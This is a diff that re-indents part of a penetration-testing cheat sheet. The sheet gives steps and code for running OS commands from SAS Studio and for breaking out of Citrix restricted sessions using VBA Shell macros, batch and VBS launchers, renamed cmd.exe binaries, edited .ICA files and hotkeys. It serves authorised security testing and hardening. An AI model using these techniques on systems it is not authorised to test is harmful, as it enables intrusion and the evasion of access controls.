@@ -684,12 +684,12 @@ Note that SAS server security policies must permit the relevant functionality. O
 ➤ Step 1. Log into the SAS studio web interface (development application for SAS)
 ➤ Step 2. Create a new SAS program
 ➤ Step 3. Use native SAS features in your SAS code to execute OS commands  
-	   	   + Example 1: Executing a UNIX command using the 'X Statement' (X command ; )
-	            > SAS code: "x ls -l;" 
-	   	   + Example 2: Executing a UNIX command using the 'CALL SYSTEM' routine from a DATA step
-	     	    > SAS code: "data _null_; call system ('id > /tmp/audit.txt'); run;"
-	   	   + Example 3: Executing several UNIX commands using the '%SYSEXEC macro'
-	    	    > SAS code: "%macro pwdls;   %sysexec %str(pwd;ls -l);   %mend pwdls;   %pwdls;"
+           + Example 1: Executing a UNIX command using the 'X Statement' (X command ; )
+	         > SAS code: "x ls -l;" 
+           + Example 2: Executing a UNIX command using the 'CALL SYSTEM' routine from a DATA step
+	     	 > SAS code: "data _null_; call system ('id > /tmp/audit.txt'); run;"
+           + Example 3: Executing several UNIX commands using the '%SYSEXEC macro'
+	    	 > SAS code: "%macro pwdls;   %sysexec %str(pwd;ls -l);   %mend pwdls;   %pwdls;"
 ➤ Step 4. Run your SAS program to execute the OS commands on the remote SAS underlying server
 ```
 
@@ -1003,108 +1003,108 @@ Example 1 - You have access to Office software (e.g., excel) on the Citrix porta
 ➤ Step 2. Under "Customize the Ribbon" and under Main Tabs, select the Developer check box, and then press OK.
 ➤ Step 3. Go to the Developper tab and create a new macro and insert the following VBA code:
 
-   	      + Example 1 - Starting PowerShell
-			Sub test()
-				Dim RETVAL
-				RETVAL = Shell("C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", 1)
-			End Sub
+	+ Example 1 - Starting PowerShell
+		Sub test()
+			Dim RETVAL
+			RETVAL = Shell("C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", 1)
+		End Sub
 
-   	      + Example 2 - Executing OS commands using "cmd /K"
-			Sub mycmd()
-				Dim Result As String
-				Dim Name As String
-				Dim mycmd As String
-				mycmd = "cmd.exe /k hostname"
-				'mycmd = Sheet1.Cells(1, 1)
-				'Name = "Shell command result"
-				'Sheets.Add , Sheets(Sheets.Count)
-				'Sheets(Sheets.Count).Name = Name
-				Shell (mycmd)
-				'Sheets(Sheets.Count).Cells(16, 2) = Result
-				MsgBox "Command successfully executed."
-			End Sub
+	+ Example 2 - Executing OS commands using "cmd /K"
+		Sub mycmd()
+			Dim Result As String
+			Dim Name As String
+			Dim mycmd As String
+			mycmd = "cmd.exe /k hostname"
+			'mycmd = Sheet1.Cells(1, 1)
+			'Name = "Shell command result"
+			'Sheets.Add , Sheets(Sheets.Count)
+			'Sheets(Sheets.Count).Name = Name
+			Shell (mycmd)
+			'Sheets(Sheets.Count).Cells(16, 2) = Result
+			MsgBox "Command successfully executed."
+		End Sub
 
-   	      + Example 3 - Gaining an "file explorer"
-			Sub BrowseFolder  
-				Set oXL=CreateObject("Excel.Application")  
-				File_Name=oXL.GetOpenFilename("All Files (*.*),*.*",,"Select file",False)  
-				If File_Name = "False" then  
-				Msgbox "Try Again"  
-				Set oXL=nothing  
-				Exit sub  
-				End If  
-				ActiveDocument.Variables("vFileName").SetContent File_Name, True  
-			End Sub
+	+ Example 3 - Gaining an "file explorer"
+		Sub BrowseFolder  
+			Set oXL=CreateObject("Excel.Application")  
+			File_Name=oXL.GetOpenFilename("All Files (*.*),*.*",,"Select file",False)  
+			If File_Name = "False" then  
+			Msgbox "Try Again"  
+			Set oXL=nothing  
+			Exit sub  
+			End If  
+			ActiveDocument.Variables("vFileName").SetContent File_Name, True  
+		End Sub
 ➤ Step 4. Save and run the macro to excute your commands. 
 ```
 ```
 Example 2 - You have access to a Web browser on the Citrix portal (msedge, firefox, chrome) 
 
 ➤ Step 1. Use one of the multiple Web browser functions to start a Windows file explorer such as for examples:
-		  A - "Properties" > "Security" > "Certificates" > "Add or Import" > "Browse" button => Done !
-		  B - "File" or "Save as" buttons => Done !
-		  C - Use the "Help", "Open", "Search" and "Print" features
+	A - "Properties" > "Security" > "Certificates" > "Add or Import" > "Browse" button => Done !
+	B - "File" or "Save as" buttons => Done !
+	C - Use the "Help", "Open", "Search" and "Print" features
 ➤ Step 2. Then browse the Windows file system, and:
-          + Option 1 
-		    Select and double click on "cdm.exe" or "powershell.exe". If you are blocked  try to copy the binary "cdm.exe" 
-			or "powershell.exe" and to rename it to "msedge", "notepad" or "explorer.exe" to bypass basic restrictions based
-			on binary name and to be able to run it.
+	+ Option 1 
+	  Select and double click on "cdm.exe" or "powershell.exe". If you are blocked  try to copy the binary "cdm.exe" 
+	  or "powershell.exe" and to rename it to "msedge", "notepad" or "explorer.exe" to bypass basic restrictions based
+	  on binary name and to be able to run it.
 
-          + Option 2
- 			Create a batch file (e.g., cmd.bat) with:
-			- cmd.exe
-				or
-			- echo off
-			  command
-			  echo on
+	+ Option 2
+	  Create a batch file (e.g., cmd.bat) with:
+	  - cmd.exe
+	  or
+	  - echo off
+	  command
+	  echo on
 
-          + Option 3 
-			Create a Host Scripting File (cmd.vbs) with:
-				Option Explicit
-				Dim objShell
-				Set objShell = CreateObject("WScript.Shell")
-				objShell.Run "%comspec% /k"
-				WScript.Quit 	
+	+ Option 3 
+	  Create a Host Scripting File (cmd.vbs) with:
+	    Option Explicit
+	    Dim objShell
+	    Set objShell = CreateObject("WScript.Shell")
+	    objShell.Run "%comspec% /k"
+	    WScript.Quit 	
 ➤ Step 3. Obtain a command prompt (cmd or powershell)		
 ```
 ```
 Example 3 - You have access to the following software on the Citrix portal: SQLDevelopper, WinSCP, Putty, or SAPGui.
-		    + Use the "Help" or "About" page to pop-up the default browser (for example by clicking on an URL/HyperLink)
-		    + Use the "Print" or "Save" or "Import" or "Export" function to pop-up a Windows file explorer and then create and open an excel file or a .bat file
-		    + Play with the plugins and add-ons 
+	  + Use the "Help" or "About" page to pop-up the default browser (for example by clicking on an URL/HyperLink)
+	  + Use the "Print" or "Save" or "Import" or "Export" function to pop-up a Windows file explorer and then create and open an excel file or a .bat file
+	  + Play with the plugins and add-ons 
 ```
 ```
 Example 4 - You have access to tAdobe PDF file reader on the Citrix portal
-			> Use the "Save as" or "Print" function to pop-up a Windows file explorer and then create and open an excel file or a .bat file
-			> Use the "Browser" function to browse local and network share folders and then escape from the CITRIX restricted environment/sandbox
+	  + Use the "Save as" or "Print" function to pop-up a Windows file explorer and then create and open an excel file or a .bat file
+	  + Use the "Browser" function to browse local and network share folders and then escape from the CITRIX restricted environment/sandbox
 ```
 ```
 Example 5 - Alter the default .ICA file (e.g., Application-cible.ICA)
-			+ Examples:
-			  > InitialProgram=cmd.exe
-			  > InitialProgram=c:\windows\system32\cmd.exe
-			  > InitialProgram=explorer.exe
+	  + Examples:
+	    > InitialProgram=cmd.exe
+	    > InitialProgram=c:\windows\system32\cmd.exe
+	    > InitialProgram=explorer.exe
 ```
 ```
 Example 6 - Use keyboard shortcuts and hotkeys to break-out from the Citrix restricted environement
-		  > Ctrl + h				View History
-		  > Ctrl + n				New Browser
-		  > Shift + Left Click		New Browser 
-		  > Ctrl + o				Internet Address (browse feature)
-		  > Ctrl + p				Print (to file) 
-		  > Right Click (Shift + F10) 
-			- Save Image As
-			- View Source
-		  > F1						Jump to URL
-		  > SHIFT + F2				Toggle Title Bar 
-		  > SHIFT + F1				Local Task List
-		  > SHIFT + F3				Close Remote Application
-		  > CTRL + F1				Displays Windows Security Desktop – Ctrl+Alt+Del
-		  > CTRL + F2				Remote Task List
-		  > CTRL + F3				Remote Task Manager (Ctrl+Shift+ESC)
-		  > ALT + F2				Cycle through programs 
-		  > ALT+PLUS				Alt+TAB
-		  > ALT+MINUS				ALT+SHIFT+TAB
+> Ctrl + h				View History
+> Ctrl + n				New Browser
+> Shift + Left Click	New Browser 
+> Ctrl + o				Internet Address (browse feature)
+> Ctrl + p				Print (to file) 
+> Right Click (Shift + F10) 
+  - Save Image As
+  - View Source
+> F1					Jump to URL
+> SHIFT + F2			Toggle Title Bar 
+> SHIFT + F1			Local Task List
+> SHIFT + F3			Close Remote Application
+> CTRL + F1				Displays Windows Security Desktop – Ctrl+Alt+Del
+> CTRL + F2				Remote Task List
+> CTRL + F3				Remote Task Manager (Ctrl+Shift+ESC)
+> ALT + F2				Cycle through programs 
+> ALT+PLUS				Alt+TAB
+> ALT+MINUS				ALT+SHIFT+TAB
 ```
 -----------------
 
